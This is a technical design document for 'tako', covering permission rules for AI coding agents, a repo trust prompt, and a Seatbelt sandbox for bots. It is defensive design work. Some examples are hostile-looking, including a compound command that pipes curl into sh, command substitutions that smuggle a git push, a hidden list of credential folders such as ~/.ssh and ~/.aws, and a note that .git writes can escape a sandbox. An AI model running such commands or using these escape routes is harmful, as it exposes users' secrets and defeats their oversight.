@@ -1,0 +1,603 @@
+# 0006 Safety gates: permission rules, repo trust, and the bot sandbox
+
+**Status:** Draft · 2026-12-19
+
+## Context
+
+tako answers an agent's permission prompts from your rules, runs a repo's config only after you trust the repo, and runs each bot in a sandbox it controls. This TDD plans that build. It's the plan for issue #79.
+
+It covers what these issues build:
+
+| Issue | What it needs from this TDD                                                                                        |
+| ----- | ------------------------------------------------------------------------------------------------------------------ |
+| #26   | Nothing new: [TDD 0005](0005-agents.md#modes) sets the mode. This TDD says how rules act in each mode              |
+| #27   | Rule parsing, scope merge, the answer flow in each mode, **Always allow**, shipped deny rules, the `deny` hand-off |
+| #28   | The trust prompt, the hash of what you trusted, the diff, `${keychain:…}` only in global files, repo bots off      |
+| #29   | The sandbox interface, its macOS backend, the fallback, `use_own`, and what the profile adds                       |
+
+It follows these docs:
+
+| Doc                                          | What it decides for this build                                                                                            |
+| -------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------- |
+| [ADR 0003](../adrs/0003-agents.md)           | The agent profile: `modes`, [`deny`](../adrs/0003-agents.md#deny), [`sandbox`](../adrs/0003-agents.md#sandbox), `isolate` |
+| [ADR 0006](../adrs/0006-system.md)           | Secrets live in the Keychain. Only `takod` reads them. Redaction removes every Keychain value                             |
+| [ADR 0012](../adrs/0012-mcp-servers.md)      | The MCP server lists, global and repo, and `${keychain:…}` in a server's values                                           |
+| [ADR 0013](../adrs/0013-permission-modes.md) | Five modes, the rule format, four scopes, deny beats ask beats allow, how tako applies rules, bots refuse                 |
+| [ADR 0014](../adrs/0014-trust-sandbox.md)    | Repo trust, Keychain values only in global files, shipped deny rules, two sandbox layers, the Seatbelt profile            |
+| [ADR 0018](../adrs/0018-bot-files.md)        | A bot's `mode` and `permissions`. Repo bots and schedules start off                                                       |
+| [ADR 0019](../adrs/0019-shipped-agents.md)   | Each shipped agent's deny syntax, own sandbox, and `sandbox.bot` values                                                   |
+| [ADR 0020](../adrs/0020-profile-delivery.md) | `deny` reaches the agent through `meta`, `args`, `env`, or a file                                                         |
+| [TDD 0002](0002-takod.md)                    | Method names and error codes                                                                                              |
+| [TDD 0003](0003-storage.md)                  | `settings.yaml` writes, `repos/<repo ID>/trust.yaml`, the watcher routes `.tako/` and `.agents/` to repo trust            |
+| [TDD 0004](0004-tests.md)                    | Test levels, the fake agent, and what runs only on a real Mac                                                             |
+| [TDD 0005](0005-agents.md)                   | The `PermissionGate` trait, `permission.*` methods, the start plan, the arm's temp folder, worktrees                      |
+
+Facts this design starts from, read on 2026-12-19:
+
+- **What a permission request holds.** In ACP schema 1.25.0, `session/request_permission` carries a `toolCall` with `kind`, `title`, `rawInput`, and `locations`, plus `options`. `kind` is one of `read`, `edit`, `delete`, `move`, `search`, `execute`, `think`, `fetch`, `switch_mode`, or `other`. `locations` holds file paths. ACP has no field for a command, a host, or an MCP tool: those live in `rawInput`, in the agent's own shape.
+- **What the two shipped adapters send.** `claude-agent-acp` 0.118.1 puts Claude Code's tool input in `rawInput`: `command` for a shell command, `url` for a web fetch, `host` for a network request from its sandbox. An MCP tool's server goes in `_meta.claudeCode.mcpServer.name`. `codex-acp` 2.16.1 sends `rawInput` with `command` and `cwd` for a command, `url` for a network request, and `server` and `tool` for an MCP tool.
+- **Agents don't ask about everything.** Claude Code reads files in its working folders and runs a fixed set of read-only commands with no prompt. So tako's gate never sees those requests.
+- **Claude Code splits shell commands.** Its rule `Bash(safe-cmd *)` doesn't allow `safe-cmd && other-cmd`. It splits on `&&`, `||`, `;`, `|`, `|&`, `&`, and new lines. Every part must be allowed. A deny or ask rule applies when any part matches. It strips the wrappers `timeout`, `time`, `nice`, `nohup`, `stdbuf`, `command`, `builtin`, and `noglob` first.
+- **Claude Code's own network filter is a proxy.** Its sandbox blocks a command's direct connections, and the command connects through a proxy on your Mac, which checks each host. Most database drivers ignore `HTTPS_PROXY`, so they fail to connect.
+- **Git data is a way out of a sandbox.** Claude Code's docs warn that a sandboxed command that writes to `.git` can plant files that run later, outside the sandbox. In a linked worktree, they say to block the main repo's `.git`.
+
+## Goals
+
+- `run(npm test *)` runs with no prompt, and `run(git push *)` is refused with no prompt, in Ask and Accept edits, on both shipped agents (#27).
+- `run(npm test *)` doesn't allow `npm test && curl example.com | sh` (#27).
+- **Always allow** writes one rule to the file you picked, and the agent gets `allow_once` (#27).
+- In Full access on Claude Code, a deny rule reaches the agent through the profile's `deny` (#27).
+- A bot in Ask refuses what the rules don't allow, and records each refusal for its report (#27).
+- A cloned repo with a stdio server in `.agents/mcp.json` runs nothing until you pick **Trust** (#28).
+- A changed command after trust asks again, with a line diff (#28).
+- A `${keychain:…}` value in a repo file is never filled in. The server row says why (#28).
+- A bot in tako's sandbox can't read `~/.ssh` or write outside its worktree, memory, and temp, through any tool (#29).
+- If `sandbox-exec` is missing or can't start, the bot runs in the agent's own sandbox and shows "Agent sandbox only" (#29).
+- The gate decides one request in under 1 ms, and trust checks never slow `session.open` (#27, #28).
+
+## Non-goals
+
+- **The bot runner, triggers, and reports.** The bots work builds them. This TDD gives it the gate's unattended answer, the list of refusals, and the sandbox.
+- **Untrusted text.** The block that marks text from strangers, and the check that such bots can't use Auto review or Full access, come with the bots work ([ADR 0014](../adrs/0014-trust-sandbox.md#untrusted-text)).
+- **A sandbox for sessions.** Sessions use the agent's own sandbox only ([ADR 0014](../adrs/0014-trust-sandbox.md#sandbox)). tako's sandbox is for bots.
+- **Linux.** bubblewrap comes later. The interface is ready for it.
+- **Host rules inside tako's sandbox.** Seatbelt can't match a host. See [Open](#open).
+- **Rules for the agent's own built-in tools tako never sees.** tako can't remove a tool over ACP. A deny rule holds on those only through the profile's `deny`.
+- **Skills in `.agents/skills/`.** The agent reads them, not tako. Repo trust covers what tako runs.
+- **Defense against your own user.** As in [TDD 0002](0002-takod.md#checks), a program that runs as you can change any of these files.
+
+## Design
+
+```
+  agent ──request_permission──► PermissionGate (TDD 0005)
+                                   │
+                    ┌──────────────┼───────────────────┐
+                    ▼              ▼                   ▼
+             request reader    rule set           unattended answer
+             (profile           (global, repo,     (bots: refuse,
+              `requests`)        bot or arm,         record)
+                                 shipped)
+                                   ▲
+                                   │ only after trust
+                             repo trust ◄── watcher on .tako/, .agents/
+                                   │
+  start plan (TDD 0005) ◄── deny hand-off, Keychain values, sandbox wrap
+```
+
+### Parts
+
+| Part            | Module                       | Job                                                                              |
+| --------------- | ---------------------------- | -------------------------------------------------------------------------------- |
+| Rules           | `rules` in `takod`           | Parse rules, merge scopes, match an action. No I/O                               |
+| Shell splitter  | `rules::shell`               | Split a command into simple commands, strip wrappers, say when it can't          |
+| Request reader  | `acp::request`               | Turn a permission request into actions: commands, paths, a host, an MCP tool     |
+| Gate            | `acp::permission`            | TDD 0005's `PermissionGate`, now with rules. Picks the agent's option ID         |
+| Rule writer     | `rules::write`               | Add or remove a rule in `settings.yaml`, `.tako/permissions.yaml`, or a bot file |
+| Deny hand-off   | `agents::start`              | Turn the merged deny rules into the profile's `deny` form, for the start plan    |
+| Repo trust      | `trust`                      | Hash repo config, compare with what you trusted, build the summary and the diff  |
+| Keychain values | `secrets::fill`              | Fill `${keychain:…}` in a global file. Refuse in any other file                  |
+| Sandbox         | `sandbox` in `tako-platform` | The `Sandbox` trait and its Seatbelt backend                                     |
+| Sandbox policy  | `bots::sandbox` in `takod`   | Build a bot's policy from the profile, the bot, and its folders. No I/O          |
+
+### Rules
+
+You write rules in the [ADR 0013 format](../adrs/0013-permission-modes.md#rules). The parser turns each line into one typed rule:
+
+| Rule            | How it matches                                                                                                                              |
+| --------------- | ------------------------------------------------------------------------------------------------------------------------------------------- |
+| `run(cmd)`      | Word by word, after the [shell splitter](#shell-commands). A last word `*` matches any more words, or none. A `*` anywhere else is an error |
+| `edit(path)`    | A glob on the real, absolute path of a file the agent writes, moves, or deletes                                                             |
+| `read(path)`    | The same, for a file the agent reads or searches                                                                                            |
+| `fetch(host)`   | `example.com` matches that host only. `*.example.com` matches every subdomain, not `example.com` itself                                     |
+| `mcp(srv/tool)` | The server and tool names, exact. `srv/*` matches every tool of the server                                                                  |
+
+**Paths.** The glob uses `globset`: `*` stays inside one folder name, `**` crosses folders.
+
+| Pattern                   | Base                                                              |
+| ------------------------- | ----------------------------------------------------------------- |
+| `~/…`                     | Your home folder                                                  |
+| `/…`                      | The path as written                                               |
+| With a `/`, like `src/**` | Each root the arm works in: its worktree and each session folder  |
+| No `/`, like `.env`       | That name in any folder under those roots, like `.gitignore` does |
+
+tako resolves symlinks in the request's path before it matches, so a link can't dodge a rule. A path that doesn't exist yet resolves through its nearest folder that does.
+
+**Scopes.** The rule set for one arm or bot is the union of these lists:
+
+| Scope   | From                                                                                             | When                                      |
+| ------- | ------------------------------------------------------------------------------------------------ | ----------------------------------------- |
+| Shipped | Inside `takod`: ADR 0014's [default deny rules](../adrs/0014-trust-sandbox.md#only-takod-pushes) | Always                                    |
+| Global  | `~/.tako/settings.yaml`, `permissions`                                                           | Always                                    |
+| Repo    | `.tako/permissions.yaml` in each session folder                                                  | Only after you trust that repo            |
+| Bot     | The bot's file, `permissions`                                                                    | For that bot                              |
+| Arm     | The arm's file, `permissions`                                                                    | For that arm. A repo arm only after trust |
+
+One action, checked against the whole set: any deny rule wins, then any ask rule, then any allow rule. A narrow rule never beats a broad one, and no scope can lift another scope's deny. So a repo can add allow rules, which is why the trust prompt lists them.
+
+**A rule that doesn't parse.** tako drops it and shows the file, line, and rule, like any broken file ([TDD 0003](0003-storage.md#yaml-and-frontmatter)). A broken allow or ask rule makes tako ask more. A broken deny rule would make it ask less, so until you fix it, tako treats every action of that rule's type as an ask rule. `tako check` reports it too.
+
+**Compiled once.** The rule set compiles into one `GlobSet` per type and a word tree for `run`, when an arm starts and when a rule file changes. A running arm gets the new set at its next request.
+
+### Shell commands
+
+`run` rules need the commands inside a command line. The splitter is small and strict:
+
+1. Split on `&&`, `||`, `;`, `|`, `|&`, `&`, and new lines, outside quotes.
+2. In each part, drop leading `NAME=value` words, then the wrappers Claude Code strips: `timeout` with its arguments, `time`, `nice`, `nohup`, `stdbuf`, `command`, `builtin`, and `noglob`.
+3. A whole command of the form `bash -c '…'`, `zsh -lc '…'`, or `sh -c '…'` is split again from step 1, once. Some agents send every command this way `[AI INFERRED]`.
+4. Words keep their quotes removed, the way the shell would pass them.
+
+The splitter gives up on `$(…)`, backticks, `<(…)`, `(…)`, `{ …; }`, here-documents, `eval`, `xargs`, `find -exec`, a second level of `sh -c`, and quotes that don't close. Then:
+
+- **No allow rule can match.** The command isn't covered, so you're asked, or a bot refuses.
+- **Deny and ask rules still look.** tako matches them against every run of words in the whole command line. A deny rule `git push *` refuses `echo $(git push origin main)`.
+
+| Command                            | `run(npm test *)` allows it? | `run(git push *)` denies it? |
+| ---------------------------------- | ---------------------------- | ---------------------------- |
+| `npm test -- --watch=false`        | Yes                          | No                           |
+| `CI=1 timeout 60 npm test`         | Yes                          | No                           |
+| `npm test && git push origin main` | No: `git push` part          | Yes                          |
+| `bash -lc 'npm test'`              | Yes                          | No                           |
+| `echo "$(git push -f)"`            | No: gave up                  | Yes                          |
+
+### Requests
+
+A rule needs a command, a path, a host, or a tool. The request reader gets them in two ways.
+
+**From ACP's own fields, for every agent:**
+
+| `kind`                      | Action                                   |
+| --------------------------- | ---------------------------------------- |
+| `edit`, `delete`, `move`    | `edit` of each `locations` path          |
+| `read`, `search`            | `read` of each `locations` path          |
+| `switch_mode`               | A mode change. Never answered from rules |
+| `think`, `other`, no `kind` | Unknown                                  |
+
+**From the profile, for the rest.** ACP has no field for a command, a host, or an MCP tool, and tako's code never names an agent. So a new optional profile field, `requests`, says where each one sits, as JSON Pointers into the request's `toolCall`. Claude Code's:
+
+```yaml
+requests:
+    command: [/rawInput/command]
+    url: [/rawInput/url]
+    host: [/rawInput/host]
+    mcp:
+        server: /_meta/claudeCode/mcpServer/name
+        name: /_meta/claudeCode/toolName
+        pattern: "mcp__{srv}__{tool}"
+```
+
+Codex's:
+
+```yaml
+requests:
+    command: [/rawInput/command]
+    url: [/rawInput/url]
+    mcp:
+        server: /rawInput/server
+        tool: /rawInput/tool
+```
+
+| Field         | Action it gives                                                                                                       |
+| ------------- | --------------------------------------------------------------------------------------------------------------------- |
+| `command`     | `run`, through the shell splitter. The first pointer that holds a string wins                                         |
+| `url`, `host` | `fetch` of the URL's host, or of the host. Checked before `command`, so a network request inside a command is a fetch |
+| `mcp`         | `mcp` with a server and a tool. `pattern` takes them apart from one name                                              |
+
+A request with no `requests` match and an unknown `kind` is **unknown**: no rule matches it. A profile with no `requests` field still gets `edit` and `read` rules. Its `run`, `fetch`, and `mcp` rules never match, so those requests ask. This field changes the profile schema in [ADR 0003](../adrs/0003-agents.md#agent-profiles). See [Open](#open).
+
+### Gate
+
+The gate is [TDD 0005's `PermissionGate`](0005-agents.md#permission-gate), with the same trait and `Decision`. It reads more from `ArmContext`. These fields are additions, not a change to the trait:
+
+| Field        | What it holds                                              |
+| ------------ | ---------------------------------------------------------- |
+| `mode`       | The arm's mode, and the profile's `refuse_all` for it      |
+| `rules`      | The compiled rule set for this arm or bot, behind an `Arc` |
+| `requests`   | The profile's `requests`                                   |
+| `roots`      | The worktree and the session folders, for relative rules   |
+| `unattended` | `true` for a bot. No one can answer                        |
+| `refusals`   | Where a bot's refusals go, for its report                  |
+
+`decide` runs these steps:
+
+1. **`refuse_all`:** reject.
+2. **Read the request** into actions. One request can hold several: a compound command, or an edit of two files.
+3. **Deny:** if any action matches a deny rule, reject.
+4. **Mode change or unknown:** ask.
+5. **Ask:** if any action matches an ask rule, ask.
+6. **Allow:** if every action matches an allow rule, allow. In Read only, only `read` allow rules count.
+7. **Otherwise:** ask.
+
+Then the answer:
+
+| Result | Session                                       | Bot (`unattended`)                              |
+| ------ | --------------------------------------------- | ----------------------------------------------- |
+| Allow  | `Answer` with the agent's `allow_once` option | The same                                        |
+| Reject | `Answer` with `reject_once`                   | The same, and a refusal goes to `refusals`      |
+| Ask    | `Decision::Ask`: you see the prompt           | `reject_once`, and a refusal goes to `refusals` |
+
+- **Option IDs.** The gate picks the agent's option by its `kind`, never by its name. With no `reject_once`, it picks `reject_always`. With no `allow_once`, it asks, and a bot rejects.
+- **A bot never gets `Decision::Ask`.** A bot waits for no one ([ADR 0013](../adrs/0013-permission-modes.md#bots)).
+- **A refusal** holds the time, the arm, the tool call's title, the actions, and the rule that refused it, or "No rule allows it". The bot's report shows the list, with **Allow and run again** ([ADR 0013](../adrs/0013-permission-modes.md#bots)).
+- **A bot's `fetch()` deny rules** skip the profile's `sandbox.bot.network` hosts, so a bot can always reach its agent's API ([ADR 0003](../adrs/0003-agents.md#sandbox)).
+
+#### In each mode
+
+| Mode         | Who decides                                                                                                   |
+| ------------ | ------------------------------------------------------------------------------------------------------------- |
+| Read only    | The agent's own read-only mode, then the gate. With `refuse_all`, every request is refused                    |
+| Ask          | The gate, for every request the agent sends                                                                   |
+| Accept edits | The gate. The agent doesn't ask about edits in its worktree, so the gate never sees them. See [Open](#open) 6 |
+| Auto review  | The agent's reviewer, and the deny rules from `deny`. The gate answers the few requests that still come       |
+| Full access  | Deny rules from `deny` only. The gate answers what still comes, like Claude Code's safety checks              |
+
+### Always allow
+
+The app shows tako's own buttons on a prompt, not the agent's: **Allow**, **Always allow…**, and **Reject**. It hides the agent's `allow_always` and `reject_always`, so "always" lives in tako, not in the agent ([ADR 0013](../adrs/0013-permission-modes.md#how-tako-applies-rules)).
+
+1. **Always allow…** opens the rule, ready to edit:
+
+    | Action           | Suggested rule                                                                       |
+    | ---------------- | ------------------------------------------------------------------------------------ |
+    | Command          | The program, plus its next word if it doesn't start with `-`, then `*`: `npm test *` |
+    | Compound command | One rule for each part that no rule allows yet                                       |
+    | Edit, read       | The path, relative to the repo when it's inside one                                  |
+    | Fetch            | The host                                                                             |
+    | MCP tool         | `srv/tool`                                                                           |
+
+2. You pick **Global** or **Repo**. Repo shows only when the session folder is a trusted repo.
+3. The app calls `permission_rule.add`, then `permission.answer` with the agent's `allow_once` option.
+4. `takod` runs the gate again on every other open request of the session. The ones the new rule now covers get their answer and `permission.closed`.
+
+**Where it writes.** Global: `settings.yaml`, through the settings store's `yaml-edit` path ([TDD 0003](0003-storage.md#settingsyaml)), so your comments stay. Repo: `.tako/permissions.yaml` in your session folder, never in a worktree, written atomically. tako wrote that file on your answer, so it updates the trust record for it too, and you aren't asked to trust your own rule. If the file already had changes you hadn't trusted, tako leaves the record as it was.
+
+**Allow and run again** on a bot's refusal does the same, with the bot's file as the target.
+
+### Deny hand-off
+
+In Auto review and Full access, the agent doesn't ask, so tako gives it the deny rules at the start, through the profile's [`deny`](../adrs/0003-agents.md#deny) ([ADR 0020](../adrs/0020-profile-delivery.md)). TDD 0005's [start plan](0005-agents.md#start-plan) already places the result. This TDD gives it the list:
+
+1. Take the arm's merged deny rules, with the bot's `sandbox.bot.network` hosts left out.
+2. Expand each path to absolute paths. A relative pattern becomes one rule per root. `.env` becomes `<root>/**/.env`. `~` becomes your home.
+3. Fill each rule type's template. A type with no template is left out.
+4. Hand the list to the start plan, which passes it as `meta`, `args`, `env`, or `file`.
+
+**Warnings on the mode picker.** `deny_coverage(profile, rules)` lists the rule types that won't reach the agent: all of them with no `deny`, or the types with no template. Auto review and Full access show "Deny rules for `fetch` don't reach Gemini CLI" or "No deny rules reach Codex in this mode".
+
+**Rules added later** reach a running agent only when it starts again, since `session/new` takes them once. The gate still applies them to every request it sees. The app shows "Starts with the next arm" on a new deny rule while an arm runs in Auto review or Full access.
+
+Whether tako also passes deny rules in Ask and Accept edits is [open](#open).
+
+### Repo trust
+
+Trust covers the files that make tako run something: `.agents/mcp.json` and every file in `.tako/` ([ADR 0014](../adrs/0014-trust-sandbox.md#repo-trust)). tako reads them only from your session folder, never from an arm's worktree. So an arm that edits `.tako/permissions.yaml` in its worktree changes nothing until you merge it, and then tako asks.
+
+**Data.** In `~/.tako/repos/<repo ID>/` ([TDD 0003](0003-storage.md#tako)):
+
+```yaml
+# trust.yaml
+trusted: 2026-12-19T10:42:00Z
+digest: 3f1c…
+files:
+    .agents/mcp.json: 9ab2…
+    .tako/permissions.yaml: 41d0…
+    .tako/bots/triage.md: c7e5…
+```
+
+- `files` maps each path to the `blake3` hash of its bytes. `digest` is the `blake3` of the sorted list of paths and hashes, so one value stands for the whole set.
+- `trusted/` next to it holds a copy of each file you trusted. That's what the diff compares with. TDD 0003 lists `trust.yaml` only, so this adds one folder there.
+- **Not now** writes nothing. tako asks again the next time you open the repo. The session shows a banner with **Review**.
+
+**States.** `none`: the repo has no such files. `untrusted`: never trusted. `trusted`: every file matches. `changed`: a file was added, removed, or edited since you trusted it.
+
+**Flow.**
+
+1. `session.open` or `session.add_folder` returns at once. Then, off the fast path, `trust` hashes the folder's config files.
+2. Until the check ends, and whenever the state isn't `trusted`, tako uses none of the repo's config: no servers in `session/new`, no repo rules, arms, loops, bots, or schedules. The code still works.
+3. For `untrusted` or `changed`, `takod` sends `repo_trust.asked`. The app shows the prompt in the session. It lists what would run, parsed from each file:
+
+    | From                     | What the prompt lists                                                         |
+    | ------------------------ | ----------------------------------------------------------------------------- |
+    | `.agents/mcp.json`       | Each stdio server's full command, args, and env names. Each http server's URL |
+    | `.tako/bots/`            | Each bot: trigger, mode, MCP servers, and rules                               |
+    | `.tako/schedules/`       | Each schedule: when, and its command                                          |
+    | `.tako/arms/`            | Each arm: agent, tools, and rules                                             |
+    | `.tako/loops/`           | Each loop and its stages                                                      |
+    | `.tako/permissions.yaml` | Every rule. Allow rules first                                                 |
+    | Any other file           | Its path, and "tako will read this"                                           |
+
+    A `${keychain:…}` value shows as a warning: "Repo files can't use Keychain values". A file that doesn't parse shows as text. For `changed`, each changed file shows a line diff against `trusted/`.
+
+4. **Trust** calls `repo_trust.set` with the `digest` the prompt showed. If the files changed while it was open, `takod` refuses with `-32014`, and a new prompt shows. Otherwise it writes `trust.yaml` and `trusted/`, then turns the repo's config on.
+5. **The watcher** routes changes in `.tako/` and `.agents/` to `trust` ([TDD 0003](0003-storage.md#watcher)). A changed hash turns the repo's config off at once for new arms and bot runs. Running ones keep what they loaded.
+
+**Repo bots and schedules start off.** After you trust a repo, each of its bots and schedules stays off until you turn it on ([ADR 0018](../adrs/0018-bot-files.md#where-they-live)). The repo's settings file, `repos/<repo ID>/settings.yaml`, keeps the names under `on`. The bots work adds the switch. Each stays on after you trust a later change: you saw the diff.
+
+**Files that aren't plain.** A symlink in `.tako/` that points outside the repo isn't followed. The prompt lists it, and tako ignores it even after trust. A file over 1 MiB isn't read, like every tako file ([TDD 0003](0003-storage.md#yaml-and-frontmatter)).
+
+**The agent's own repo config** isn't in tako's trust. `codex-acp` loads a repo's `.codex/config.toml` before you trust the repo in tako ([ADR 0014](../adrs/0014-trust-sandbox.md#codex-bots)). How tako sets each agent's own trust is [open](#open).
+
+### Keychain values
+
+`${keychain:name}` works only in files under the tako home ([ADR 0014](../adrs/0014-trust-sandbox.md#secrets)).
+
+```rust
+fn fill(value: &str, origin: &Path, home: &Path, store: &dyn SecretStore) -> Result<String, FillError>;
+```
+
+1. `origin` is the file the value came from. tako resolves its symlinks, and the home's. If the real path isn't inside the real home, any `${keychain:` in it fails with `FillError::RepoFile`. A symlink from `~/.tako/mcp.json` to a repo file doesn't pass.
+2. Each `${keychain:name}` is replaced, anywhere in the string: `"Bearer ${keychain:linear-token}"` works. `name` follows [TDD 0002's rule](0002-takod.md#methods-in-m1).
+3. `takod` fills every string in a server entry, `command`, `args`, `env`, `url`, and `headers`, just before `session/new`, `session/load`, or `session/resume`. Never earlier.
+
+| What fails             | What you see on the server's row                                                                           |
+| ---------------------- | ---------------------------------------------------------------------------------------------------------- |
+| A repo file            | "Repo files can't use Keychain values. Move this server to `~/.tako/mcp.json`." tako leaves the server out |
+| No secret by that name | "The secret `linear-token` isn't set", with **Set**. tako leaves the server out                            |
+| The Keychain refuses   | The Keychain's message. tako leaves the server out                                                         |
+
+A filled value never reaches the log, the session file, or `arm.update`. Logs show `${keychain:name}`. Redaction removes Keychain values from transcripts ([ADR 0006](../adrs/0006-system.md)).
+
+### Sandbox
+
+Two layers ([ADR 0014](../adrs/0014-trust-sandbox.md#sandbox)). Layer 1, the agent's own sandbox, is the profile's `sandbox.on`, which TDD 0005's start plan already sends. Layer 2 is tako's, for bots only, and lives behind one interface:
+
+```rust
+pub trait Sandbox: Send + Sync {
+    fn check(&self) -> SandboxState;
+    fn wrap(&self, plan: StartPlan, policy: &SandboxPolicy) -> Result<StartPlan, SandboxError>;
+}
+
+pub enum SandboxState {
+    Ready,
+    Missing(String),
+}
+
+pub struct SandboxPolicy {
+    pub home: PathBuf,
+    pub writes: Vec<PathRule>,
+    pub protect: Vec<PathRule>,
+    pub hidden: Vec<PathBuf>,
+    pub readable: Vec<PathBuf>,
+    pub folders: Vec<PathBuf>,
+    pub env: Vec<(String, String)>,
+}
+
+pub enum PathRule {
+    Folder(PathBuf),
+    Prefix(PathBuf),
+    File(PathBuf),
+}
+```
+
+- `wrap` takes TDD 0005's start plan and returns a new one. It's the one place the runner wraps a bot's command ([TDD 0005](0005-agents.md#start-plan)).
+- Backends: `Seatbelt` now. bubblewrap, and Endpoint Security if Apple removes `sandbox-exec`, later.
+- **No I/O in the policy.** `bots::sandbox` builds it from the profile, the bot, and its folders, so a unit test checks it with no Mac.
+
+**The policy for a bot:**
+
+| Field      | Holds                                                                                                                                                      |
+| ---------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| `writes`   | The worktree, the memory folder, the bot's temp, the `/dev` files from ADR 0014's profile, and `sandbox.bot.writes`. A path that ends in `*` is a `Prefix` |
+| `protect`  | Writes denied after `writes`: agent settings, hooks, rules, and instructions. See [Open](#open)                                                            |
+| `hidden`   | `~/.ssh`, `~/.aws`, `~/.config/gh`, `~/.gnupg`, and `~/.tako`                                                                                              |
+| `readable` | Holes in `hidden`: the pinned adapter, the worktree, the memory folder                                                                                     |
+| `folders`  | Every folder between `~/.tako` and each readable path, for metadata reads only. Node needs them                                                            |
+| `env`      | `TMPDIR` and `TMPPREFIX` set to the bot's temp, then `sandbox.bot.env` with `{tmp}` filled                                                                 |
+
+Every path is a real path: `/private/var/…`, not `/var/…` ([ADR 0014](../adrs/0014-trust-sandbox.md#the-profile)).
+
+**The bot's temp.** The arm's temp folder is `$TMPDIR/tako/arms/<arm>/` ([TDD 0005](0005-agents.md#start-plan)). The bot writes only to `tmp/` inside it. The profile file and any `deny` file sit next to `tmp/`, where the bot can read them but not change them.
+
+#### Seatbelt backend
+
+1. **Render** ADR 0014's [profile](../adrs/0014-trust-sandbox.md#the-profile) from the policy, in its order: `(allow default)`, deny writes, allow `writes`, deny `protect`, deny reads of `hidden`, allow `readable`, allow metadata of `folders`.
+2. **No path in the text.** Each path goes in as a parameter, `-D P0=/Users/…`, and the profile names `(param "P0")`. A `Prefix` becomes `(regex (string-append "^" (param "P3")))`, so `takod` escapes regex characters in that value: `.` becomes `\.`.
+3. **Write** the profile to `sandbox.sb` in the arm's temp folder, mode `0600`.
+4. **Wrap:** the program becomes `/usr/bin/sandbox-exec`, with `-f sandbox.sb`, the `-D` values, then the old program and its args. The start plan's env gets `policy.env`. The agent's own sandbox goes off with the profile's `sandbox.off`, since a sandbox can't start inside another.
+
+**`check`** runs `/usr/bin/sandbox-exec -p "(version 1)(allow default)" /usr/bin/true` once when `takod` starts, on a blocking thread, with a 2-second limit. A missing file, a time-out, or a non-zero exit gives `Missing` with the reason. Settings › Agents shows it.
+
+#### Fallback
+
+| When                                                                                                         | What tako does                                                                                                  |
+| ------------------------------------------------------------------------------------------------------------ | --------------------------------------------------------------------------------------------------------------- |
+| `check` says `Missing`                                                                                       | Start the bot with no wrap, its own sandbox on with `sandbox.on`, and your rules. It shows "Agent sandbox only" |
+| The wrapped agent exits before `initialize` answers, and its stderr holds `sandbox-exec:` or `sandbox_apply` | The same, once for this run. The log keeps the stderr                                                           |
+| It exits early for any other reason                                                                          | The bot run fails, like an arm, with its last stderr lines. No fallback                                         |
+| The profile has no `sandbox` field                                                                           | See [Open](#open): there's no layer 1 to fall back to                                                           |
+
+A fallback only on these two signs means a broken profile can't quietly drop a bot to a weaker sandbox.
+
+#### `use_own` bots
+
+With `sandbox.bot.use_own: true`, like Codex, tako doesn't wrap the agent ([ADR 0014](../adrs/0014-trust-sandbox.md#codex-bots)). It keeps the agent's sandbox on, sets the bot's mode, and answers every request through the gate. The bot shows "Agent sandbox only". Its MCP servers run outside the agent's sandbox, which is [open](#open).
+
+### Interfaces
+
+New JSON-RPC methods and notifications, named by [TDD 0002's rule](0002-takod.md#names):
+
+| Name                     | Kind         | Params                                                                                      | Result or payload                                                                    |
+| ------------------------ | ------------ | ------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------ |
+| `permission_rule.list`   | Request      | `session`, or none for global only                                                          | `rules`: each with `scope`, `list`, `rule`, `file`. `errors`: rules that don't parse |
+| `permission_rule.add`    | Request      | `scope` (`global`, `repo`, `bot`), `repo` or `bot`, `list` (`allow`, `ask`, `deny`), `rule` | `{}`                                                                                 |
+| `permission_rule.remove` | Request      | The same                                                                                    | `{}`, or `-32004` if no such rule                                                    |
+| `repo_trust.get`         | Request      | `folder`                                                                                    | `repo`, `state`, `digest`, `items`, `changes`: a diff per changed file               |
+| `repo_trust.set`         | Request      | `folder`, `digest`                                                                          | `{}`                                                                                 |
+| `repo_trust.asked`       | Notification |                                                                                             | `folder`, `repo`, `state`                                                            |
+| `repo_trust.changed`     | Notification |                                                                                             | `folder`, `repo`, `state`                                                            |
+| `sandbox.check`          | Request      | none                                                                                        | `state`: `ready` or `missing`, `reason`                                              |
+
+- `permission_rule` is the glossary's "Permission rule". `permission.*` from TDD 0005 stays the name for one open request.
+- **Not now** calls nothing. It only closes the prompt.
+
+New error codes, after TDD 0005's:
+
+| Code     | Name          | When                                                               | `data`             |
+| -------- | ------------- | ------------------------------------------------------------------ | ------------------ |
+| `-32013` | Bad rule      | `permission_rule.add` with a rule that doesn't parse               | `rule`, `message`  |
+| `-32014` | Trust changed | `repo_trust.set` with a `digest` that no longer matches the files  | `folder`, `digest` |
+| `-32015` | Not trusted   | `permission_rule.add` with `scope: repo` on a repo you don't trust | `repo`             |
+
+### Flow: a session prompt, answered from rules
+
+1. The Writer arm, in Accept edits, asks to run `CI=1 npm test && git push`.
+2. The gate reads `rawInput.command` through the profile's `requests`, and splits it: `npm test`, `git push`.
+3. `git push` matches the shipped deny rule `run(git push *)`. The gate answers `reject_once`. You see no prompt. The tool call shows as refused, with the rule.
+4. The arm runs `npm test` alone. `run(npm test *)` allows it. The gate answers `allow_once`.
+5. The arm asks to run `cargo fmt`. No rule covers it, so the gate returns `Ask`, and `permission.asked` goes to the app.
+6. You pick **Always allow…**, keep `cargo fmt *`, and pick **Repo**. The rule lands in `.tako/permissions.yaml`, the trust record follows it, and the agent gets `allow_once`.
+
+### Errors
+
+| What fails                                        | What you see                                                                                                                        |
+| ------------------------------------------------- | ----------------------------------------------------------------------------------------------------------------------------------- |
+| A rule doesn't parse                              | Settings › Agents and `tako check`: the file, line, and rule. A broken deny rule: "tako asks before every `run` until you fix this" |
+| `settings.yaml` doesn't parse on **Always allow** | "Fix settings.yaml first", from the settings store. The agent gets nothing until you answer again                                   |
+| The trust check can't read a file                 | The prompt lists the path and the error. The repo stays untrusted                                                                   |
+| The files change while the prompt is open         | The prompt reloads with the new files                                                                                               |
+| A Keychain value in a repo file                   | The server row: "Repo files can't use Keychain values"                                                                              |
+| `sandbox-exec` is missing or fails to start       | The bot's chip: "Agent sandbox only", with the reason                                                                               |
